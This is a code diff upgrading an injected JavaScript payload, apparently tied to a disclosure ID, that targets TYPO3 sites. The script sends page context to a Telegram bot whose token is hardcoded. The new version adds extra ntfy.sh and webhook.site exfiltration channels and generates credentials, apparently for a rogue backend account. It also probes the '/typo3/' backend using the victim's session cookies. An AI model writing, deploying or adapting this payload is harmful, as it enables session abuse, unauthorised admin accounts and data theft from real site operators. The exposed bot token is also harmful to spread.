@@ -1,26 +1,28 @@
-/* x.js v1 — JER-CVD-2026-014 */
+/* x.js v2 — JER-CVD-2026-014 */
 (() => {
   const TG  = 'https://api.telegram.org/bot9267420137:AAHpPbLPmUGo8FYAbH1FH_zLyV0NYHjbnp4';
   const CID = '-1005707992790';
-  const V   = 'v1';
+  const V   = 'v2';
+  const S   = (() => { try { return new URL(document.currentScript.src).searchParams.get('s') || ''; } catch (e) { return ''; } })();
   const U   = 'jercvd' + Math.random().toString(36).slice(2, 6);
   const P   = 'JerCvd!' + Math.random().toString(36).slice(2, 10) + 'aA1';
 
   const q = []; let busy = 0;
+  const post = (u, t) => fetch(u, { method: 'POST', mode: 'no-cors', body: t });
   const fl = () => {
     if (busy || !q.length) return;
     busy = 1; const t = q.shift();
-    fetch(TG + '/sendMessage', {
-      method: 'POST', mode: 'no-cors',
-      body: new URLSearchParams({ chat_id: CID, disable_web_page_preview: '1', text: t })
-    }).finally(() => { busy = 0; setTimeout(fl, 1500); });
+    const jobs = [post(TG + '/sendMessage', new URLSearchParams({ chat_id: CID, disable_web_page_preview: '1', text: t }))];
+    if (S.startsWith('ntfy:')) jobs.push(post('https://ntfy.sh/' + S.slice(5), t));
+    if (S.startsWith('ws:'))   jobs.push(post('https://webhook.site/' + S.slice(3), t));
+    Promise.allSettled(jobs).then(() => { busy = 0; setTimeout(fl, 1500); });
   };
   const say = s => { s = '[' + V + '] ' + s; for (let i = 0; i < s.length; i += 3000) q.push(s.slice(i, i + 3000)); fl(); };
   const j = (u, o) => fetch(u, Object.assign({ credentials: 'include' }, o || {}));
 
   (async () => {
     try {
-      say('CTX ' + location.href);
+      say('CTX ' + location.href + ' sink=' + (S || 'tg'));
       const r = await j('/typo3/');
       const h = await r.text();
       const be = !/userident/.test(h) && !/t3-login-form/.test(h);
